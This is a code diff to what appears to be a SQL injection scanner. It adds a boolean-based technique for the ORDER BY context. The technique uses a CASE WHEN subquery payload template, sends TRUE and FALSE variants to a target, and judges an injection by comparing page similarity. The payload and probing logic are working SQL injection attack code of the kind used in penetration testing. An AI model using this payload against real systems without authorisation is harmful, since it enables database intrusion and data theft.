@@ -122,6 +122,35 @@ class Detector:
                     ),
                     f"boolean-based hit (Δsim={sim_true - sim_false:.2f})",
                 )
+        return self._order_by(point, base)
+
+    # In ORDER BY a value isn't quoted and AND doesn't fit, so the condition
+    # goes in a second sort key: TRUE sorts by a constant and leaves the page
+    # as it was, FALSE runs a subquery that returns two rows and breaks it.
+    ORDER_BY = ",(SELECT (CASE WHEN ({cond}) THEN 1 ELSE 1*(SELECT 1 UNION SELECT 2) END))"
+
+    def _order_by(self, point: InjectionPoint, base: Response) -> TechniqueResult:
+        true_p = self.ORDER_BY.replace("{cond}", "1=1")
+        false_p = self.ORDER_BY.replace("{cond}", "1=2")
+        t = self.ctrl.send(self.target, point, true_p).response
+        f = self.ctrl.send(self.target, point, false_p).response
+        if Outcome.NETWORK_ERROR in (t.outcome, f.outcome):
+            return TechniqueResult(None, "no boolean differential observed")
+        sim_true = _similarity(base.text, t.text)
+        sim_false = _similarity(base.text, f.text)
+        if sim_true > 0.95 and (sim_true - sim_false) > 0.1:
+            return TechniqueResult(
+                Finding(
+                    point=point,
+                    technique=Technique.BOOLEAN,
+                    payload=true_p,
+                    prefix="",
+                    suffix="",
+                    template=self.ORDER_BY,
+                    notes=f"ORDER BY context; TRUE~baseline sim={sim_true:.2f}, FALSE sim={sim_false:.2f}",
+                ),
+                f"boolean-based hit in ORDER BY (Δsim={sim_true - sim_false:.2f})",
+            )
         return TechniqueResult(None, "no boolean differential observed")
 
     # ------------------------------------------------------------------ #
